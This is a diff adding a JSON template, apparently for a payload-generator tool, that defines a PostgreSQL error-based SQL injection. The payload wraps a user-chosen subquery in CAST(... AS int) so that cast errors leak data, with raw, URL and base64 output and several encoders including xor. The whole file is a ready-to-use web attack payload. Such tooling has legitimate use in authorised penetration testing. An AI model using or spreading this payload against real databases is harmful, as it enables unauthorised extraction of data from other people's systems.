@@ -1,0 +1,31 @@
+{
+  "id": "sqli.postgres.error",
+  "category": "sqli",
+  "name": "PostgreSQL error-based injection (CAST)",
+  "description": "CAST(... AS int) leaks data via cast error. PostgreSQL.",
+  "fields": [
+    {
+      "name": "query",
+      "type": "textarea",
+      "label": "Subquery",
+      "default": "SELECT version()",
+      "description": "Injected subquery/expression"
+    }
+  ],
+  "template": "' AND 1=CAST(({{query}}) AS int)-- -",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor"
+  ],
+  "escapeContext": "none",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
